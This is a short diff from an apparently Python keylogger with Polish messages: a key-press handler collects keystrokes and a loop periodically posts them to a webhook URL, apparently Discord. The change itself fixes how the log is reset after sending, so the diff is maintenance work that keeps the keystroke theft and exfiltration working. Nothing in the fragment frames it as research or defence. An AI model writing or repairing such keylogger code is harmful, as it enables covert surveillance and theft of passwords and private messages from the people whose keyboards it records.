@@ -52,6 +52,7 @@ def on_press(key):
     key_log.append(entry)
 
 def send_log():
+    global key_log
     while True:
         time.sleep(SEND_INTERVAL)
         if key_log:
@@ -77,7 +78,7 @@ def send_log():
                     response = requests.post(WEBHOOK_URL, json={"content": message})
                     if response.status_code != 204:
                         print(f"Nie udało się wysłać loga: {response.status_code} - {response.text}")
-                key_log.clear()
+                key_log = []
             except Exception as e:
                 print(f"Nie udało się wysłać loga: {e}")
 
